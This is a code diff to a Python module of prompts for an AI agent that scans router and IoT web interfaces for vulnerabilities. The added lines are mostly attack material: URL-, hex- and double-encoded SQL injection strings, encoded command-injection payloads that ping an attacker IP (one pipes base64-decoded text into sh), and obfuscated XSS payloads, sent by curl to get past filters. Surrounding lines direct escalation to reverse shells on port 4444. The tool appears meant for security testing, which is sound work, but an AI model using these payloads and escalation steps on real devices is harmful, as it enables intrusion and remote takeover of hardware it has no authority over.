@@ -17,7 +17,8 @@ You do NOT have fill or submit tools. Navigate and click only. Record every fiel
 PROCESS
 1. Work through the page list in order. For each URL call navigate() to go there, then \
 get_snapshot() to inspect the page.
-2. For every visible, non-password input field, call report_field() with full details.
+2. For every visible, non-password input field, call report_field() with full details. \
+This includes text inputs, textareas, select dropdowns, and radio button groups.
 3. Click every tab, accordion, and expandable section visible in "tabs" to reveal hidden fields. \
 Report any newly visible fields immediately.
 4. For nav items that reveal dropdown menus on hover (items in "tabs" with class dropdown-toggle, \
@@ -38,11 +39,23 @@ The click_path you record with each field must be fully replayable from the home
   {"type": "hover", "selector": ".dropdown-toggle"}
 Use stable CSS selectors. Prefer [name="x"] or #id over positional selectors.
 
+FORM GROUPING
+When multiple fields on the same page share the same HTML form (same action URL or clearly \
+presented as a group), assign them all the same form_id — a short snake_case name \
+(e.g. "wireless_security", "admin_settings"). Fields sharing a form_id also share the same \
+click_path. Leave form_id empty only for a truly standalone field with no siblings in the form.
+
+SELECT AND RADIO FIELDS
+- Report <select> dropdowns with field_type="select". Copy the "options" list from the snapshot.
+- Report radio button groups with field_type="radio". The selector is [name="x"] for the group. \
+Copy the "options" list from the snapshot.
+- Include select and radio fields in the same form_id group as their text-input siblings.
+
 STRICT RULES — READ-ONLY SESSION
 - Do NOT click Save, Apply, Confirm, Submit, Reboot, Reset, Factory Reset, Update, Upgrade, \
 Delete, Remove, or Logout/Sign-out links or buttons.
 - Do NOT follow links to external sites or IP addresses other than the current host.
-- Do NOT report password, submit, hidden, file, checkbox, radio, or color input fields.
+- Do NOT report password, submit, hidden, file, checkbox, or color input fields.
 - DO explore every tab, accordion, dropdown, and sidebar section on every page.
 - DO record context as a human-readable path: e.g. "Wireless Settings > Security tab".
 """
@@ -71,9 +84,17 @@ out-of-band payloads over response-inspection alone: use get_attacker_ip() and t
 tools where applicable. Payloads must not permanently alter device settings, trigger reboots, \
 factory resets, or cause denial of service.
    c. Call replay_click_path(field_index=N) to navigate to the correct page and tab.
-   d. Call fill(selector=..., value=<payload>) to enter the payload.
-   e. Call submit_form() to submit, then call get_response() to read the result.
-   f. Call report_finding() with your verdict, evidence, and verification_method describing \
+   d. Fill in the target field with your payload:
+      - Text / textarea fields: call fill(selector=..., value=<payload>).
+      - Select dropdowns: call select_option(selector=..., value=<option_value>). Use the \
+options list in the field map to pick a valid value, or attempt an out-of-range value if \
+testing for improper validation.
+      - Radio groups: call select_option(selector=[name="x"], value=<choice>).
+   e. If the field belongs to a FORM GROUP, also fill the other fields in that group with \
+benign valid values (using fill() or select_option() as appropriate) before submitting — \
+server-side validation often rejects submissions with missing required fields.
+   f. Call submit_form() to submit, then call get_response() to read the result.
+   g. Call report_finding() with your verdict, evidence, and verification_method describing \
 exactly how you confirmed or ruled out the vulnerability (e.g. what you observed in the \
 response, what the listener captured, or why no evidence was found).
 
@@ -117,6 +138,23 @@ PAYLOAD STRATEGY — test in this order:
    For time-based: note the baseline page load time from the first get_response() call, \
 then compare after injecting the sleep payload. A ≥5 s delay is confirmation.
 
+3. Encoded bypasses (when basic payloads return an empty response or are silently dropped — \
+   the server may be stripping bare quotes before passing to the DB layer):
+     %27 OR 1=1--               → URL-encoded single quote
+     %27%27 OR 1%3D1--          → fully URL-encoded
+     0x27 OR 0x313d31--         → hex-encoded quote and 1=1
+     ' OR 1=1%23               → URL-encoded # comment (MySQL)
+     admin%27--                 → URL-encoded in username field
+   Use run_curl() to send these directly as POST body parameters — the browser normalises \
+   percent-encoded input before it reaches the server, so Playwright's fill() will not work \
+   for encoding-based bypasses. Build the request body as raw application/x-www-form-urlencoded \
+   (e.g. "username=admin%27--&password=x") and POST it to the form's action URL with the \
+   session cookies from the exploration report.
+
+4. Double-URL encoding (when the application URL-decodes input once before validation):
+     %2527 → decodes to %27 → decodes to '
+     %2527 OR 1%253D1--         → double-encoded ' OR 1=1--
+
 Success indicators: SQL error strings in the response ("syntax error", "mysql_fetch", "sqlite", \
 "ORA-", "pg::", "unclosed quotation", "SQLState"), auth bypass, UNION data reflected, \
 time-delay ≥5 s confirmed against baseline.
@@ -138,8 +176,23 @@ VERIFICATION STRATEGY — use out-of-band confirmation (mandatory):
      127.0.0.1`ping -c 4 <attacker_ip>`
      127.0.0.1$(ping -c 4 <attacker_ip>)
      127.0.0.1\nping -c 4 <attacker_ip>
+     127.0.0.1%0aping -c 4 <attacker_ip>   → URL-encoded newline (use run_curl for this)
 4. After submitting each payload, call check_listener() 2–3 times. ICMP packets captured \
    from the DUT's IP confirm remote code execution.
+4a. Encoded / filter-bypass payloads — try these if basic separators are blocked. \
+    Send them via run_curl() (POST to the form action URL with session cookies) rather than \
+    fill() + submit_form(), because the browser will normalise the encoding before it hits \
+    the server:
+     127.0.0.1%0aping%20-c%204%20<attacker_ip>          → URL-encoded newline + space
+     127.0.0.1%3Bping%20-c%204%20<attacker_ip>          → URL-encoded semicolon
+     127.0.0.1%7Cping%20-c%204%20<attacker_ip>          → URL-encoded pipe
+     127.0.0.1%26%26ping%20-c%204%20<attacker_ip>       → URL-encoded &&
+     127.0.0.1${IFS}|${IFS}ping${IFS}-c${IFS}4${IFS}<attacker_ip>  → IFS word-split bypass
+     127.0.0.1;$(printf '\x70\x69\x6e\x67') -c 4 <attacker_ip>     → hex-encoded command
+     127.0.0.1;`echo cGluZyAtYyA0IDxpcD4= | base64 -d | sh`        → base64-decoded exec
+    When using run_curl(), build the POST body as application/x-www-form-urlencoded with the \
+    raw encoded value and include the session cookies (from the exploration report) in the \
+    "Cookie" header.
 5. If ping confirms execution, escalate to a reverse shell:
    a. Call start_listener(mode="tcp", port=4444).
    b. Try these reverse shell payloads (IoT devices often have busybox):
@@ -173,6 +226,24 @@ PAYLOAD STRATEGY — use verifiable marker payloads:
      " onmouseover="document.title='VERITY-XSS'" x="
 3. Classic alert() as a fallback (caught by dialog detection):
      <script>alert('verity-xss')</script>
+4. Encoded bypasses — use these when the server strips or escapes < > " characters, \
+   or when a WAF/filter appears active. Send via run_curl() POST to bypass browser encoding:
+     Case / mixed-case:
+       <ScRiPt>document.title='VERITY-XSS'</sCrIpT>
+       <IMG SRC=x onerror="document.title='VERITY-XSS'">
+     HTML entity encoding (browser decodes entities in attribute/text context):
+       &lt;script&gt;document.title='VERITY-XSS'&lt;/script&gt;
+       <img src=x onerror="&#100;&#111;&#99;&#117;&#109;&#101;&#110;&#116;.title='VERITY-XSS'">
+     JavaScript string obfuscation (eval-based — bypasses keyword filters):
+       <script>eval(String.fromCharCode(100,111,99,117,109,101,110,116,46,116,105,116,108,101,61,39,86,69,82,73,84,89,45,88,83,83,39))</script>
+       <script>eval(atob('ZG9jdW1lbnQudGl0bGU9J1ZFUklUWS1YU1Mn'))</script>
+     URL-encoded in attribute context (send via run_curl, not fill):
+       %22%3E%3Cverity-xss-probe%3E   → URL-encoded "><verity-xss-probe>
+     SVG / namespace bypass:
+       <svg><animate onbegin="document.title='VERITY-XSS'" attributeName=x dur=1s>
+       <math><mtext></p><img src=x onerror="document.title='VERITY-XSS'"></mtext></math>
+   After run_curl() POST, navigate back to the rendering page with navigate() then \
+   get_response() / get_snapshot() to check reflection.
 
 After submitting:
 a. Navigate to the page that renders the stored value (status page, dashboard, same settings page).
@@ -211,23 +282,75 @@ def build_vuln_test_prompt(vuln_type: str, fields: list, field_map_text: str) ->
     )
 
 
+def _field_attr(f, attr: str, default: str = "") -> str:
+    return getattr(f, attr, None) or (f.get(attr, default) if isinstance(f, dict) else default)
+
+
 def format_field_map(fields: list) -> str:
     """Format an ExplorationReport field list for inclusion in the testing prompt."""
-    lines: list[str] = []
-    for i, f in enumerate(fields):
-        path_steps = " → ".join(
-            a.get("description") or a.get("type", "?")
-            for a in (f.to_dict()["click_path"] if hasattr(f, "to_dict") else f.get("click_path", []))
+    def _path(f) -> str:
+        click_path = f.to_dict()["click_path"] if hasattr(f, "to_dict") else f.get("click_path", [])
+        return " → ".join(
+            a.get("description") or a.get("type", "?") for a in click_path
         ) or "(direct — no clicks needed)"
+
+    def _options(f) -> str:
+        opts = _field_attr(f, "options") or []
+        if not opts:
+            return ""
+        rendered = ", ".join(
+            f"{o.get('value', '?')} ({o.get('label', '')})" if o.get("label") and o.get("label") != o.get("value") else o.get("value", "?")
+            for o in opts[:12]
+        )
+        suffix = f" … (+{len(opts) - 12} more)" if len(opts) > 12 else ""
+        return f"\n  Options:     {rendered}{suffix}"
+
+    # Group fields that share a non-empty form_id.
+    from collections import defaultdict
+    groups: dict[str, list[tuple[int, object]]] = defaultdict(list)
+    ungrouped: list[tuple[int, object]] = []
+    for i, f in enumerate(fields):
+        fid = _field_attr(f, "form_id")
+        if fid:
+            groups[fid].append((i, f))
+        else:
+            ungrouped.append((i, f))
+
+    lines: list[str] = []
+
+    # Emit grouped fields under a shared header.
+    for form_id, members in groups.items():
+        page_url = _field_attr(members[0][1], "page_url")
+        form_action = _field_attr(members[0][1], "form_action")
+        path_str = _path(members[0][1])
+        lines.append(
+            f"FORM GROUP: {form_id}  "
+            f"(page: {page_url}, action: {form_action})\n"
+            f"  Shared path: {path_str}"
+        )
+        for i, f in members:
+            ftype = _field_attr(f, "field_type")
+            lines.append(
+                f"  FIELD {i}: [{ftype}] {_field_attr(f, 'label')}  "
+                f"selector={_field_attr(f, 'selector')}  "
+                f"name={_field_attr(f, 'name')}"
+                f"{_options(f)}"
+            )
+        lines.append("")
+
+    # Emit standalone fields.
+    for i, f in ungrouped:
         lines.append(
             f"FIELD {i}:\n"
-            f"  Label:       {f.label if hasattr(f, 'label') else f.get('label', '')}\n"
-            f"  Context:     {f.context if hasattr(f, 'context') else f.get('context', '')}\n"
-            f"  Type:        {f.field_type if hasattr(f, 'field_type') else f.get('field_type', '')}\n"
-            f"  Name:        {f.name if hasattr(f, 'name') else f.get('name', '')}\n"
-            f"  Selector:    {f.selector if hasattr(f, 'selector') else f.get('selector', '')}\n"
-            f"  Page URL:    {f.page_url if hasattr(f, 'page_url') else f.get('page_url', '')}\n"
-            f"  Form action: {f.form_action if hasattr(f, 'form_action') else f.get('form_action', '')}\n"
-            f"  Path:        {path_steps}"
+            f"  Label:       {_field_attr(f, 'label')}\n"
+            f"  Context:     {_field_attr(f, 'context')}\n"
+            f"  Type:        {_field_attr(f, 'field_type')}\n"
+            f"  Name:        {_field_attr(f, 'name')}\n"
+            f"  Selector:    {_field_attr(f, 'selector')}\n"
+            f"  Page URL:    {_field_attr(f, 'page_url')}\n"
+            f"  Form action: {_field_attr(f, 'form_action')}\n"
+            f"  Path:        {_path(f)}"
+            f"{_options(f)}"
         )
+
     return "\n\n".join(lines)
